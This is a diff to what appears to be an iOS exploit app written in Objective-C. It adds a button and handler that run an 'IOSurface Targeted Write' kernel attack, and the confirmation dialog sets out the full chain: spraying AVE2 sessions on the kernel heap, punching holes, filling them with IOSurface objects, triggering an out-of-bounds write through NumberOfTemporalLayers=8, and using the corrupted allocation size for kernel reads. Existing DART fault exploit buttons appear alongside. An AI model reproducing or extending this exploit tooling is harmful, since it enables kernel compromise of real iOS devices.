@@ -94,9 +94,10 @@
         {@"💣 Arm DART Fault", @selector(confirmDARTArm), [UIColor colorWithRed:0.7 green:0.1 blue:0.1 alpha:1.0]},
         {@"🔄 DART Re-claim (8MB)", @selector(runDARTReclaim), UIColor.systemPurpleColor},
         {@"💥 Full DART Primitive", @selector(confirmDARTPrimitive), [UIColor colorWithRed:0.7 green:0.1 blue:0.1 alpha:1.0]},
+        {@"🎯 IOSurface Targeted Write", @selector(confirmIOSurfaceTargeted), [UIColor colorWithRed:0.1 green:0.5 blue:0.8 alpha:1.0]},
     };
 
-    for (int i = 0; i < 6; i++) {
+    for (int i = 0; i < 7; i++) {
         UIButton *btn = [UIButton buttonWithType:UIButtonTypeSystem];
         [btn setTitle:exploitBtns[i].title forState:UIControlStateNormal];
         [btn addTarget:self action:exploitBtns[i].action forControlEvents:UIControlEventTouchUpInside];
@@ -331,6 +332,34 @@
         style:UIAlertActionStyleDestructive handler:^(UIAlertAction *a) {
         [self runExploitAsync:@"Full DART Primitive" block:^NSArray<ExploitResult *> *(ExploitProgressBlock p) {
             return [AVE2Exploit executeDARTPrimitive:p reclaimSize:8];
+        }];
+    }]];
+
+    [self presentViewController:alert animated:YES completion:nil];
+}
+
+- (void)confirmIOSurfaceTargeted {
+    if (self.running) return;
+    UIAlertController *alert = [UIAlertController
+        alertControllerWithTitle:@"🎯 IOSurface-Targeted Write"
+        message:@"This targets IOSurface kernel objects with the temporal OOB:\n\n"
+                @"1. Spray AVE2 sessions on kernel heap\n"
+                @"2. Poke holes by releasing alternating sessions\n"
+                @"3. Fill holes with IOSurface objects (marker: 0x42)\n"
+                @"4. Trigger NumberOfTemporalLayers=8 OOB write\n"
+                @"5. Check IOSurface metadata/buffer for corruption\n"
+                @"6. If allocSize enlarged → OOB read for kernel data\n\n"
+                @"Lower panic risk than DART — OOB lands in IOSurface "
+                @"metadata, not critical kernel structures.\n\n"
+                @"Proceed?"
+        preferredStyle:UIAlertControllerStyleAlert];
+
+    [alert addAction:[UIAlertAction actionWithTitle:@"Cancel"
+        style:UIAlertActionStyleCancel handler:nil]];
+    [alert addAction:[UIAlertAction actionWithTitle:@"Execute"
+        style:UIAlertActionStyleDestructive handler:^(UIAlertAction *a) {
+        [self runExploitAsync:@"IOSurface Targeted Write" block:^NSArray<ExploitResult *> *(ExploitProgressBlock p) {
+            return [AVE2Exploit executeIOSurfaceTargetedWrite:p spraySize:8];
         }];
     }]];
 
